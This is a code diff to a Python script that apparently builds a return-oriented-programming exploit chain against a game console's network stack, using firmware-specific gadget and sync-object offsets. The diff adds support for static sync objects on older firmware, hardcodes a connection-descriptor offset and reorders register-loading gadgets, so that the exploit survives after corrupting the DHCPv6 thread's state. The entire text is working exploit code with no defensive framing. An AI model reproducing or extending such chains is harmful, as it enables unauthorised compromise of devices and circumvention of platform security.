@@ -26,7 +26,7 @@ def set_firmware(fw):
     global N_PLT_PTHREAD_CREATE, N_PLT_PTHREAD_JOIN, N_PLT_MUTEX_UNLOCK
     global N_OFF_CONN_FD, N_OFF_TMR6, N_OFF_TMR6_HEAD
     global N_BUF_RECV, N_DATA_START, N_SESSION_HEAD
-    global N_SYNC_OBJ_PTR, N_SYNC_SIGNAL, N_THREAD_EXIT
+    global N_SYNC_OBJ_PTR, N_SYNC_OBJ_DIRECT, N_SYNC_SIGNAL, N_THREAD_EXIT
 
     _active_fw = fw
     _lc = get_fw(LC_GADGETS, fw)
@@ -66,13 +66,14 @@ def set_firmware(fw):
     N_PLT_PTHREAD_CREATE = _sn['plt_pthread_create']
     N_PLT_PTHREAD_JOIN   = _sn['plt_pthread_join']
     N_PLT_MUTEX_UNLOCK   = _sn['plt_pthread_mutex_unlock']
-    N_OFF_CONN_FD    = _sn['buf_recv'] + 0x1000
+    N_OFF_CONN_FD    = 0x85000
     N_OFF_TMR6       = _sn['timer_mgr']
     N_OFF_TMR6_HEAD  = _sn['timer_mgr'] + 8
     N_BUF_RECV       = _sn['buf_recv']
     N_DATA_START     = _sn['data_start']
     N_SESSION_HEAD   = _sn['session_head']
-    N_SYNC_OBJ_PTR   = _sn['sync_obj_ptr']
+    N_SYNC_OBJ_PTR   = _sn.get('sync_obj_ptr')
+    N_SYNC_OBJ_DIRECT = _sn.get('sync_obj_direct')
     N_SYNC_SIGNAL    = _sn.get('sync_signal')
     N_THREAD_EXIT    = _sn.get('thread_exit')
 
@@ -305,30 +306,43 @@ class Rop:
         self.pop_rdi(N + N_DATA_START)
         self.store()
         # Release sceNetSync(3) — the DHCPv6 thread holds this lock.
-        # Unlock mutex, then signal so the next waiter can proceed.
-        self.pop_rdi(N + N_SYNC_OBJ_PTR)
-        self.qw(LOAD)                       # RAX = sync_obj ptr
-        unlock_slot = self.pos() + 8
-        self.pop_rdi(0)
-        self.store()                         # save for unlock
-        # Unlock mutex (sync_obj + 0x00 = mutex)
-        self.align()
-        self.set(unlock_slot, self.addr(self.pos() + 8))
-        self.pop_rdi(0)                      # patched to sync_obj
-        self.qw(N + N_PLT_MUTEX_UNLOCK)
-        # Signal: sceNetSyncSignal(sync_id=3, value=1)
-        # This sets signal value and broadcasts condvar.
-        self.align()
-        self.pop_rdi(N + N_SYNC_OBJ_PTR)
-        self.qw(LOAD)                       # RAX = sync_obj
-        sig_slot = self.pos() + 8
-        self.pop_rdi(0)
-        self.store()
-        self.align()
-        self.set(sig_slot, self.addr(self.pos() + 8))
-        self.pop_rdi(0)                      # patched to sync_obj
-        self.pop_rsi(1)                      # signal value = 1
-        self.qw(N + N_SYNC_SIGNAL)
+        # 2.xx–5.xx: sync objects are static in BSS (direct address).
+        # 6.xx+: sync objects are heap-allocated via pointer table.
+        if N_SYNC_OBJ_DIRECT is not None:
+            # Direct: sync object at known static BSS address
+            sync_addr = N + N_SYNC_OBJ_DIRECT
+            self.align()
+            self.pop_rdi(sync_addr)
+            self.qw(N + N_PLT_MUTEX_UNLOCK)
+            self.align()
+            self.pop_rdi(sync_addr)
+            self.pop_rsi(1)
+            self.qw(N + N_SYNC_SIGNAL)
+        elif N_SYNC_OBJ_PTR is not None:
+            # Indirect: load sync object pointer from table
+            self.pop_rdi(N + N_SYNC_OBJ_PTR)
+            self.qw(LOAD)                       # RAX = sync_obj ptr
+            unlock_slot = self.pos() + 8
+            self.pop_rdi(0)
+            self.store()                         # save for unlock
+            # Unlock mutex (sync_obj + 0x00 = mutex)
+            self.align()
+            self.set(unlock_slot, self.addr(self.pos() + 8))
+            self.pop_rdi(0)                      # patched to sync_obj
+            self.qw(N + N_PLT_MUTEX_UNLOCK)
+            # Signal: sceNetSyncSignal(sync_id=3, value=1)
+            # This sets signal value and broadcasts condvar.
+            self.align()
+            self.pop_rdi(N + N_SYNC_OBJ_PTR)
+            self.qw(LOAD)                       # RAX = sync_obj
+            sig_slot = self.pos() + 8
+            self.pop_rdi(0)
+            self.store()
+            self.align()
+            self.set(sig_slot, self.addr(self.pos() + 8))
+            self.pop_rdi(0)                      # patched to sync_obj
+            self.pop_rsi(1)                      # signal value = 1
+            self.qw(N + N_SYNC_SIGNAL)
 
     def repair_lists_only(self):
         """Zero only timer_mgr/session_list/BSS unlink artifacts (the
@@ -360,6 +374,18 @@ class Rop:
         (hours-later waiter timeouts / CE-108262-9)."""
         N = self.N
         LOAD = self.LC + LC_LOAD_RDI
+        if N_SYNC_OBJ_DIRECT is not None:
+            sync_addr = N + N_SYNC_OBJ_DIRECT
+            self.align()
+            self.pop_rdi(sync_addr)
+            self.qw(N + N_PLT_MUTEX_UNLOCK)
+            self.align()
+            self.pop_rdi(sync_addr)
+            self.pop_rsi(1)
+            self.qw(N + N_SYNC_SIGNAL)
+            return
+        if N_SYNC_OBJ_PTR is None:
+            return
         self.pop_rdi(N + N_SYNC_OBJ_PTR)
         self.qw(LOAD)                       # RAX = sync_obj ptr
         unlock_slot = self.pos() + 8
@@ -384,7 +410,7 @@ class Rop:
     def call5_lk(self, name, a1, a2, a3, a4):
         """Call a 5-arg LK function.  5th arg (R8) is stale — OK for
         sysctlbyname writes (R8 ≥ 4) and aio_multi_wait mode 0 (unused)."""
-        self.pop_rdi(a1); self.pop_rsi(a2); self.pop_rdx(a3); self.pop_rcx(a4)
+        self.pop_rdi(a1); self.pop_rdx(a3); self.pop_rsi(a2); self.pop_rcx(a4)
         self.call_lk(name)
 
     def sysctlbyname_read(self, name_addr, out_addr, lenp_addr):
